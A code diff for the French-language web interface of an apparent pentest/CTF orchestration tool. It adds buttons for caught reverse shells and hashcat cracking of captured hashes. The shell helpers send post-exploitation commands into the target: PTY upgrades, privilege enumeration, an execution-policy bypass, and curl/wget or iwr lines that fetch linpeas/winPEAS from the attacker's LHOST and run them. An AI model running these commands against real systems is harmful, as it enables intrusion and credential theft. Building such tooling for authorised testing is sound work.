@@ -76,7 +76,7 @@ async function loadWorkspaces(select) {
 async function openWorkspace(name) {
   S.ws = name; localStorage.setItem("chocows", name);
   S.job = null; consoleReset(); $("#console").textContent = ""; $("#flt-count").textContent = ""; $("#console-title").textContent = "Sélectionne un job";
-  $("#stdin-form").hidden = true; $("#console-stop").hidden = true;
+  $("#stdin-form").hidden = true; $("#shell-tools").hidden = true; $("#console-stop").hidden = true;
   await Promise.all([refreshState(), refreshJobs(), refreshRuns()]);
 }
 
@@ -450,7 +450,8 @@ function renderRun() {
 }
 
 // ── Lancement d'un outil ──────────────────────────────────────────────────────
-const LABELS = { target: "Cible", url: "URL", domain: "Domaine", query: "Recherche", user: "Utilisateur",
+const LABELS = { hash_mode: "Mode hashcat (-m)", hashfile: "Fichier de hashes", wordlist_passwords: "Wordlist",
+  wordlist_users: "Liste d'utilisateurs", wordlist_dirs: "Wordlist", wordlist_vhosts: "Wordlist", target: "Cible", url: "URL", domain: "Domaine", query: "Recherche", user: "Utilisateur",
   password: "Mot de passe", community: "Communauté SNMP", lhost: "LHOST", lport: "LPORT", http_port: "Port HTTP" };
 
 function defaultValue(v) {
@@ -468,14 +469,14 @@ function defaultValue(v) {
   return S.reg.defaults[v] ?? "";
 }
 
-function runDialog(tool) {
+function runDialog(tool, prefill = {}) {
   const dlg = $("#dlg-run");
   $("#run-title").textContent = tool.name;
   $("#run-help").textContent = tool.help;
   $("#run-error").textContent = "";
   const fields = tool.variables.map((v) => {
     const listId = `dl-${v}`;
-    const input = h("input", { name: v, value: defaultValue(v), list: v === "url" ? listId : null,
+    const input = h("input", { name: v, value: prefill[v] ?? defaultValue(v), list: v === "url" ? listId : null,
       type: v === "password" ? "password" : "text", autocomplete: "off" });
     return h("label", {}, LABELS[v] || v, input,
       v === "url" ? h("datalist", { id: listId }, S.state.urls.map((u) => h("option", { value: u }))) : null);
@@ -737,12 +738,66 @@ function scheduleConsole() {
   if (!C.pending) { C.pending = true; requestAnimationFrame(renderConsole); }
 }
 
+// ── Boutons pour les shells reçus (listener, evil-winrm…) ─────────────────────
+const SHELL_TOOLS = new Set(["listener", "evil-winrm"]);
+const SH = { os: localStorage.getItem("chocoshellos") || "linux" };
+
+function sendStdin(data) {
+  if (!S.job) return;
+  sock.send(JSON.stringify({ type: "stdin", job: S.job, data }));
+}
+
+function consoleSize() {
+  const c = $("#console");
+  const probe = h("span", {}, "M".repeat(20)); c.append(probe);
+  const w = probe.getBoundingClientRect().width / 20 || 8, hgt = probe.getBoundingClientRect().height || 18;
+  probe.remove();
+  return { cols: Math.max(80, Math.floor((c.clientWidth - 16) / w)), rows: Math.max(24, Math.floor((c.clientHeight - 16) / hgt)) };
+}
+
+function shellCommands() {
+  const lh = S.state.lhost || S.lhost || "LHOST", port = S.reg.defaults.http_port || "8000";
+  const base = `http://${lh}:${port}`;
+  const { rows, cols } = consoleSize();
+  if (SH.os === "windows") return [
+    ["Qui suis-je", "whoami /all & hostname & ipconfig", "Utilisateur, privilèges (SeImpersonate…), réseau"],
+    ["PowerShell", "powershell -nop -ep bypass", "Passer de cmd à PowerShell"],
+    ["winPEAS", `powershell -c "iwr ${base}/winPEASx64.exe -OutFile $env:TEMP\\wp.exe; & $env:TEMP\\wp.exe"`,
+      `Télécharge winPEAS depuis « Servir linpeas/winpeas » (${base}) et le lance`],
+    ["Ctrl-C", "\x03", "Envoie Ctrl-C au programme en cours"],
+  ];
+  return [
+    ["1. PTY python3", `python3 -c 'import pty; pty.spawn("/bin/bash")'`, "Vrai terminal : su, sudo, ssh deviennent utilisables"],
+    ["PTY script", "script -qc /bin/bash /dev/null", "Si python3 n'est pas sur la cible"],
+    ["2. TERM + taille", `export TERM=xterm-256color SHELL=/bin/bash; stty rows ${rows} cols ${cols}`, "Couleurs, clear, nano/vim à la bonne taille (après le PTY)"],
+    ["Qui suis-je", "id; hostname; uname -a; (ip -br a || ifconfig) 2>/dev/null; sudo -n -l 2>/dev/null", "Utilisateur, groupes, noyau, réseau, sudo sans mot de passe"],
+    ["linpeas", `(curl -s ${base}/linpeas.sh || wget -qO- ${base}/linpeas.sh) | sh`,
+      `Télécharge linpeas depuis « Servir linpeas/winpeas » (${base}) et le lance ; filtre ensuite avec Importants`],
+    ["Ctrl-C", "\x03", "Envoie Ctrl-C (seulement après le PTY, sinon le shell meurt)"],
+  ];
+}
+
+function renderShellTools(job) {
+  const box = $("#shell-tools");
+  const show = !!job && job.status === "running" && SHELL_TOOLS.has(job.tool);
+  box.hidden = !show;
+  if (!show) return;
+  if (job.tool === "evil-winrm") SH.os = "windows";
+  const osBtn = (os, label) => h("button", { type: "button", class: `seg-btn${SH.os === os ? " active ctf" : ""}`,
+    onclick: () => { SH.os = os; localStorage.setItem("chocoshellos", os); renderShellTools(job); } }, label);
+  box.replaceChildren(
+    h("div", { class: "seg" }, osBtn("linux", "Linux"), osBtn("windows", "Windows")),
+    ...shellCommands().map(([label, cmd, why]) => h("button", { type: "button", class: "ghost small", title: `${why}\n\n${cmd === "\x03" ? "Ctrl-C" : cmd}`,
+      onclick: () => { sendStdin(cmd === "\x03" ? "\x03" : cmd + "\n"); $("#stdin").focus(); } }, label)));
+}
+
 async function selectJob(id) {
   S.job = id; renderJobs();
   const job = S.jobs.find((j) => j.id === id);
   $("#console-title").textContent = job ? job.command : id;
   const running = job && job.status === "running";
   $("#stdin-form").hidden = !running; $("#console-stop").hidden = !running;
+  renderShellTools(job);
   C.imp = jobImportant(job);
   try { consoleReset(await api(`/api/workspaces/${S.ws}/jobs/${id}/log`)); }
   catch { consoleReset(); }
@@ -773,6 +828,7 @@ function connect() {
       if (msg.job.id === S.job) {
         const running = msg.job.status === "running";
         $("#stdin-form").hidden = !running; $("#console-stop").hidden = !running;
+        renderShellTools(msg.job);
       }
     } else if (msg.type === "playbook" && msg.run.workspace === S.ws) {
       const wasRunning = !!running();
@@ -931,7 +987,18 @@ function workspaceBlock() {
 }
 
 // ── Identifiants ──────────────────────────────────────────────────────────────
-const KINDS = ["mot de passe", "hash NTLM", "hash", "clé SSH", "token", "autre"];
+const KINDS = ["mot de passe", "hash NTLM", "hash AS-REP", "hash Kerberoast", "hash NetNTLMv2", "hash", "clé SSH", "token", "autre"];
+
+async function crackCred(c, all = false) {
+  try {
+    const r = await api(`/api/workspaces/${S.ws}/creds/${c.id}/hashfile`, { method: "POST", body: { all } });
+    const tool = S.reg.tools.find((t) => t.id === "hashcat");
+    if (!tool) return toast("Outil hashcat introuvable", true);
+    toast(`${r.label} : hashcat -m ${r.mode}${r.count > 1 ? ` (${r.count} hashes)` : ""}`);
+    if (!tool.installed) toast("hashcat n'est pas installé : la commande reste copiable", true);
+    runDialog(tool, { hash_mode: r.mode, hashfile: r.path });
+  } catch (e) { toast(e.message, true); }
+}
 const VALID_LABEL = (v) => (v === true ? "valide" : v === false ? "invalide" : "pas testé");
 const CR = { edit: null, show: new Set() };
 
@@ -982,10 +1049,12 @@ function credsBlock() {
         h("td", { class: "secret" }, h("code", { onclick: () => { CR.show.has(c.id) ? CR.show.delete(c.id) : CR.show.add(c.id); render(); }, title: "Afficher / masquer" }, masked(c) || "—"),
           c.secret ? h("button", { class: "ghost small", title: "Copier le secret", onclick: () => copy(c.secret) }, "⧉") : null),
         h("td", {}, h("span", { class: "badge" }, c.kind)),
-        h("td", {}, c.service), h("td", { class: "muted small" }, c.source),
+        h("td", {}, c.service), h("td", { class: "muted small" }, c.source,
+          c.note ? h("div", { class: c.note.includes("cassé") ? "cracked" : "" }, c.note) : null),
         h("td", {}, h("select", { class: `valid v-${String(c.valid)}`, onchange: (e) => setValid(c, { "true": true, "false": false }[e.target.value] ?? null) },
           [[null, "pas testé"], [true, "valide"], [false, "invalide"]].map(([v, l]) => h("option", { value: String(v), selected: v === c.valid }, l)))),
         h("td", { class: "nowrap" },
+          c.kind.includes("hash") ? h("button", { class: "small crack", title: "Casser avec hashcat (mode détecté)", onclick: () => crackCred(c) }, "Casser") : null,
           h("button", { class: "ghost small", title: "Copier utilisateur:secret", onclick: () => copy(`${c.user}:${c.secret}`) }, "u:s"),
           h("button", { class: "ghost small", title: "Modifier", onclick: () => { CR.edit = c.id; render(); } }, "✎"),
           h("button", { class: "ghost small danger-text", title: "Supprimer (2 clics)", onclick: () => del(c) }, "✕"))));
@@ -995,6 +1064,9 @@ function credsBlock() {
     h("button", { class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/users.txt`, "users.txt") }, "users.txt"),
     h("button", { class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/passwords.txt`, "passwords.txt") }, "passwords.txt"),
     hashes ? h("button", { class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/hashes.txt`, "hashes.txt") }, "hashes.txt") : null,
+    ...[...new Set(creds.filter((c) => c.kind.includes("hash") && !c.note.includes("cassé")).map((c) => c.kind))]
+      .filter((k) => creds.filter((c) => c.kind === k).length > 1)
+      .map((k) => h("button", { class: "small crack", onclick: () => crackCred(creds.find((c) => c.kind === k), true) }, `Casser tous les ${k}`)),
     h("span", { class: "muted small" }, "Les deux premiers sont alignés ligne à ligne (mots de passe pas marqués invalides)."));
 
   const t = S.state.target;
